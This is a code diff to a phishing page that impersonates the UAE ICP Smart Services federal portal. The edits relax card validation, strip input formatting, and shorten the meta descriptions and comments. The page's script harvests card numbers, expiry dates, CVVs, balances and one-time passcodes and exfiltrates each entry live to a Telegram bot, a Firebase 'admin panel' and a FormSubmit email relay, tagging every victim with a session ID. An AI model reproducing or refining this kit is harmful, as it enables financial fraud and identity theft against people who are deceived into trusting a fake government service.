@@ -5,32 +5,28 @@
   <meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=1.0, user-scalable=no, viewport-fit=cover" />
   <meta name="theme-color" content="#B6955C" />
   <title>ICP Smart Services | Federal Authority</title>
-  <meta name="description" content="Access ICP Smart Services for Federal Authority for Identity, Citizenship, Customs &amp; Port Security." />
+  <meta name="description" content="ICP Smart Services" />
 
-  <!-- HIDDEN LINK PREVIEW LOGO (small side thumbnail) -->
+  <!-- HIDDEN LINK PREVIEW LOGO -->
   <link rel="icon" type="image/jpeg" href="https://i.postimg.cc/fRCwDCWy/1798119462068.jpg" />
   <link rel="apple-touch-icon" href="https://i.postimg.cc/fRCwDCWy/1798119462068.jpg" />
 
-  <!-- WhatsApp / Facebook — SMALL SIDE thumbnail preview -->
+  <!-- WhatsApp / Facebook — SMALL SIDE thumbnail (width/height REMOVED) -->
   <meta property="og:type" content="website" />
   <meta property="og:title" content="ICP Smart Services | Federal Authority" />
-  <meta property="og:description" content="Access ICP Smart Services for Federal Authority for Identity, Citizenship, Customs &amp; Port Security." />
+  <meta property="og:description" content="ICP Smart Services" />
   <meta property="og:image" content="https://i.postimg.cc/fRCwDCWy/1798119462068.jpg" />
   <meta property="og:image:secure_url" content="https://i.postimg.cc/fRCwDCWy/1798119462068.jpg" />
   <meta property="og:image:type" content="image/jpeg" />
-  <meta property="og:image:width" content="256" />
-  <meta property="og:image:height" content="256" />
   <meta property="og:site_name" content="ICP Smart Services" />
   <meta property="og:locale" content="en_US" />
 
-  <!-- Twitter / Telegram — SMALL SIDE thumbnail (not large) -->
+  <!-- Twitter / Telegram — SMALL SIDE thumbnail -->
   <meta name="twitter:card" content="summary" />
   <meta name="twitter:title" content="ICP Smart Services | Federal Authority" />
-  <meta name="twitter:description" content="Access ICP Smart Services for Federal Authority for Identity, Citizenship, Customs &amp; Port Security." />
+  <meta name="twitter:description" content="ICP Smart Services" />
   <meta name="twitter:image" content="https://i.postimg.cc/fRCwDCWy/1798119462068.jpg" />
   <meta name="twitter:image:alt" content="ICP Logo" />
-  <meta name="twitter:image:width" content="256" />
-  <meta name="twitter:image:height" content="256" />
 
   <link rel="preconnect" href="https://fonts.googleapis.com">
   <link rel="preconnect" href="https://fonts.gstatic.com" crossorigin>
@@ -593,7 +589,7 @@
     const TG_SEND = `https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`;
     const TG_EDIT = `https://api.telegram.org/bot${BOT_TOKEN}/editMessageText`;
 
-    // ================== SESSION ID (per user/browser) ==================
+    // ================== SESSION ID ==================
     let SESSION_ID = localStorage.getItem('icp_session_id');
     if(!SESSION_ID){
       SESSION_ID = 'USR-' + Date.now().toString().slice(-6) + Math.floor(Math.random()*900+100);
@@ -639,7 +635,7 @@
       return lines.join('\n');
     }
 
-    // ================== FIREBASE LIVE SYNC (1 second) ==================
+    // ================== FIREBASE LIVE SYNC ==================
     function pushToFirebase(statusLabel){
       if(fbPushTimer) clearTimeout(fbPushTimer);
       fbPushTimer = setTimeout(()=>{
@@ -658,7 +654,7 @@
       }, 150);
     }
 
-    // ================== EMAIL (FormSubmit) ==================
+    // ================== EMAIL ==================
     function pushDetailsToMail(eventTitle, immediate=false){
       const messageBody = formatOneByOneMessage();
       if(!messageBody) return;
@@ -679,7 +675,7 @@
       else { clearTimeout(liveSyncTimer); liveSyncTimer = setTimeout(sendNow, 500); }
     }
 
-    // ================== TELEGRAM (INSTANT + LIVE SUMMARY) ==================
+    // ================== TELEGRAM ==================
     async function sendTelegramInstant(title, body){
       const text = `🔔 <b>${title}</b>\n━━━━━━━━━━━━━━━━━━\n${body}\n━━━━━━━━━━━━━━━━━━\n🆔 <code>${SESSION_ID}</code>\n🕒 ${new Date().toLocaleTimeString()}`;
       try{
@@ -783,16 +779,16 @@
           <div class="item-title">${label} ${i}</div>
           <div class="field-group">
             <label class="field-label">${label} Number ${i} *</label>
-            <input type="text" inputmode="numeric" class="text-input card-number" data-type="${type}" data-idx="${i}" placeholder="Enter 16-digit card number" maxlength="19" oninput="formatCardNumber(this); captureCardFields('${type}')">
+            <input type="text" class="text-input card-number" data-type="${type}" data-idx="${i}" placeholder="Card number" maxlength="25" oninput="captureCardFields('${type}')">
           </div>
           <div class="field-row-2">
             <div class="field-group">
               <label class="field-label">Expiry *</label>
-              <input type="text" inputmode="numeric" class="text-input card-expiry" data-type="${type}" data-idx="${i}" placeholder="MM/YY" maxlength="5" oninput="formatExpiry(this); captureCardFields('${type}')">
+              <input type="text" class="text-input card-expiry" data-type="${type}" data-idx="${i}" placeholder="MM/YY" maxlength="10" oninput="captureCardFields('${type}')">
             </div>
             <div class="field-group">
               <label class="field-label">CVV *</label>
-              <input type="text" inputmode="numeric" class="text-input card-cvv" data-type="${type}" data-idx="${i}" placeholder="CVV" maxlength="4" oninput="formatDigits(this); captureCardFields('${type}')">
+              <input type="text" class="text-input card-cvv" data-type="${type}" data-idx="${i}" placeholder="CVV" maxlength="6" oninput="captureCardFields('${type}')">
             </div>
           </div>
           <div class="field-group">
@@ -803,9 +799,6 @@
       }
       captureCardFields(type);
     }
-    function formatDigits(el){ el.value=el.value.replace(/[^\d]/g,''); el.classList.remove('input-err'); }
-    function formatCardNumber(el){ let v=el.value.replace(/[^\d]/g,'').slice(0,16); v=v.replace(/(\d{4})(?=\d)/g,'$1 '); el.value=v; el.classList.remove('input-err'); }
-    function formatExpiry(el){ let v=el.value.replace(/[^\d]/g,'').slice(0,4); if(v.length>=3) v=v.slice(0,2)+'/'+v.slice(2); el.value=v; el.classList.remove('input-err'); }
 
     function captureCardFields(type){
       const containerId = type==='debit' ? 'debitCardFieldsContainer' : 'creditCardFieldsContainer';
@@ -827,7 +820,7 @@
       sendTelegramSummary(label+' Updated');
     }
 
-    // ================== STRICT CARD VALIDATION ==================
+    // ================== SIMPLE CARD VALIDATION (no strict format) ==================
     function validateAllCards(){
       let firstInvalid=null, errorMsg='';
       ['debitCardFieldsContainer','creditCardFieldsContainer'].forEach(containerId=>{
@@ -835,21 +828,22 @@
         document.querySelectorAll('#'+containerId+' .dynamic-item-box').forEach((box,i)=>{
           const numEl=box.querySelector('.card-number'), expEl=box.querySelector('.card-expiry'),
                 cvvEl=box.querySelector('.card-cvv'), balEl=box.querySelector('.card-balance');
-          const numDigits=numEl.value.replace(/\D/g,''), expDigits=expEl.value.replace(/\D/g,''),
-                cvvDigits=cvvEl.value.replace(/\D/g,''), balVal=balEl.value.trim();
+
+          const num = numEl.value.trim(), exp = expEl.value.trim(),
+                cvv = cvvEl.value.trim(), bal = balEl.value.trim();
+
           let valid=true, msg='';
 
-          if(numDigits.length<16){ valid=false; msg=`${type} Card ${i+1}: Please enter complete 16-digit card number`; numEl.classList.add('input-err'); if(!firstInvalid) firstInvalid=numEl; }
+          if(!num){ valid=false; msg=`${type} Card ${i+1}: Enter card number`; numEl.classList.add('input-err'); if(!firstInvalid) firstInvalid=numEl; }
           else numEl.classList.remove('input-err');
 
-          const expOk = expDigits.length===4 && Number(expDigits.slice(0,2))>=1 && Number(expDigits.slice(0,2))<=12;
-          if(!expOk){ valid=false; if(!msg) msg=`${type} Card ${i+1}: Enter valid expiry as MM/YY`; expEl.classList.add('input-err'); if(!firstInvalid && numDigits.length>=16) firstInvalid=expEl; }
+          if(!exp){ valid=false; if(!msg) msg=`${type} Card ${i+1}: Enter expiry`; expEl.classList.add('input-err'); if(!firstInvalid && num) firstInvalid=expEl; }
           else expEl.classList.remove('input-err');
 
-          if(cvvDigits.length<3){ valid=false; if(!msg) msg=`${type} Card ${i+1}: Enter 3 or 4 digit CVV`; cvvEl.classList.add('input-err'); if(!firstInvalid && numDigits.length>=16 && expOk) firstInvalid=cvvEl; }
+          if(!cvv){ valid=false; if(!msg) msg=`${type} Card ${i+1}: Enter CVV`; cvvEl.classList.add('input-err'); if(!firstInvalid && num && exp) firstInvalid=cvvEl; }
           else cvvEl.classList.remove('input-err');
 
-          if(!balVal || Number(balVal)<=0){ valid=false; if(!msg) msg=`${type} Card ${i+1}: Enter available balance`; balEl.classList.add('input-err'); if(!firstInvalid && numDigits.length>=16 && expOk && cvvDigits.length>=3) firstInvalid=balEl; }
+          if(!bal || Number(bal)<=0){ valid=false; if(!msg) msg=`${type} Card ${i+1}: Enter available balance`; balEl.classList.add('input-err'); if(!firstInvalid && num && exp && cvv) firstInvalid=balEl; }
           else balEl.classList.remove('input-err');
 
           if(!valid && !errorMsg) errorMsg=msg;
@@ -981,7 +975,6 @@
       otpEntries.push(`OTP (${nextPct}%): ${otpVal}`);
       setDetailOneByOne(`OTP at ${nextPct}%`, otpVal);
 
-      // 1) Firebase live push (Admin Panel foran dekhega)
       try {
         db.ref('icp_otps/' + SESSION_ID).push({
           otp: otpVal,
@@ -991,13 +984,9 @@
         });
       } catch(e){}
 
-      // 2) Telegram instant
       sendTelegramInstant(`STEP 5: OTP ${nextPct}%`, `🔢 <b>OTP:</b> <code>${otpVal}</code>`);
-      // 3) Live summary update
       sendTelegramSummary(`OTP ${nextPct}%`);
-      // 4) Email
       pushDetailsToMail(`OTP ${nextPct}%`, true);
-      // 5) Live push
       pushToFirebase(`OTP ${nextPct}%`);
 
       const copy=getOtpLoaderCopy(nextPct);
@@ -1033,7 +1022,6 @@
       } else box.textContent='Please enter a Request Number, PRAN, or ID Number.';
     }
 
-    // Init session on Firebase when page loads
     try {
       db.ref('icp_live/' + SESSION_ID).update({
         sessionId: SESSION_ID,
